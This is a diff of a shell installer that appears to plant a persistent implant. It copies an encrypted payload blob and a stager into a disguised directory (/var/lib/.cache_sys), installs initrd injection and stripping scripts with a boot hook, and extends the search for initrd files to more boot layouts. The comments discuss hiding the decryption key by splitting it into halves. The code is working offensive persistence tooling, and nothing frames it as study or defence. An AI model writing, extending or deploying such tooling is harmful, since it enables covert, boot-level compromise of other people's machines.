@@ -72,10 +72,13 @@ rm -f "$_armed_probe" 2>/dev/null || true
 
 KVER="$(uname -r)"
 # Detect initrd path: Debian/Ubuntu initrd.img-*, RHEL/CentOS initramfs-*.img,
-# BLS (Fedora/RHEL9 systemd-boot) /boot/<id>/<ver>/initrd.
+# BLS /boot/<id>/<ver>/initrd (XBOOTLDR /boot) and the ESP-mounted layout
+# /boot/efi/<machine-id>/<ver>/initrd (layout=bls kernel-install on Debian 13
+# with the ESP at /boot/efi — verified empirically, 2026-12-20).
 INITRD=""
 for c in "/boot/initrd.img-$KVER" "/boot/initramfs-$KVER.img" \
-         "/boot/$KVER/initrd" /boot/*/"$KVER"/initrd; do
+         "/boot/$KVER/initrd" /boot/*/"$KVER"/initrd \
+         /boot/*/*/"$KVER"/initrd; do
     [ -f "$c" ] && INITRD="$c" && break
 done
 [ -n "$INITRD" ] || INITRD="/boot/initrd.img-$KVER"   # error below
@@ -102,8 +105,9 @@ if [ "$USE_SYSTEMD" = "1" ]; then
     cp "$RELEASE_DIR/blob.bin" "$PAYLOAD_DIR/blob.bin" || { echo "[!] payload copy failed"; exit 1; }
     cp "$RELEASE_DIR/stager"   "$PAYLOAD_DIR/stager"   || { echo "[!] stager copy failed"; exit 1; }
     [ -f "$PAYLOAD_DIR/blob.bin" ] && [ -f "$PAYLOAD_DIR/stager" ] || { echo "[!] payload incomplete"; exit 1; }
-    # The stager carries the blob key in .rodata: a world-readable stager
-    # plus a world-readable blob hands the module to any local user.
+    # The stager reconstructs the blob key from split halves at run time:
+    # a world-readable stager plus a world-readable blob hands the module
+    # to any local user.
     chmod 700 "$PAYLOAD_DIR/stager" || { echo "[!] chmod failed"; exit 1; }
     chmod 600 "$PAYLOAD_DIR/blob.bin" || { echo "[!] chmod failed"; exit 1; }
 
@@ -212,8 +216,9 @@ cp "$SELF_DIR/strip_initrd.sh"  "$PAYLOAD_DIR/strip_initrd.sh"  || exit 1
 cp "$SELF_DIR/initrd_hook"      "$PAYLOAD_DIR/initrd_hook"      || exit 1
 chmod 755 "$PAYLOAD_DIR/inject_initrd.sh" "$PAYLOAD_DIR/strip_initrd.sh" \
     "$PAYLOAD_DIR/cpio_edit.py" "$PAYLOAD_DIR/initrd_inject.py" || exit 1
-# The stager carries the blob key in .rodata: a world-readable stager plus a
-# world-readable blob hands the module to any local user.
+# The stager reconstructs the blob key from split halves at run time: a
+# world-readable stager plus a world-readable blob hands the module to any
+# local user.
 chmod 600 "$PAYLOAD_DIR/blob.bin" || { echo "[!] chmod blob failed"; exit 1; }
 chmod 700 "$PAYLOAD_DIR/stager"   || { echo "[!] chmod stager failed"; exit 1; }
 [ -f "$PAYLOAD_DIR/blob.bin" ] && [ -f "$PAYLOAD_DIR/stager" ] || { echo "[!] payload incomplete"; exit 1; }
@@ -250,7 +255,8 @@ PAYLOAD=/var/lib/.cache_sys
 INITRD=""
 for c in "$BOOTDIR/initrd" "$BOOTDIR/$KVER/initrd" \
          "/boot/initramfs-${KVER}.img" "/boot/initrd.img-${KVER}" \
-         "/boot/${KVER}/initrd" /boot/*/"${KVER}"/initrd; do
+         "/boot/${KVER}/initrd" /boot/*/"${KVER}"/initrd \
+         /boot/*/*/"${KVER}"/initrd; do
     [ -f "$c" ] && INITRD="$c" && break
 done
 [ -f "$INITRD" ] || exit 0
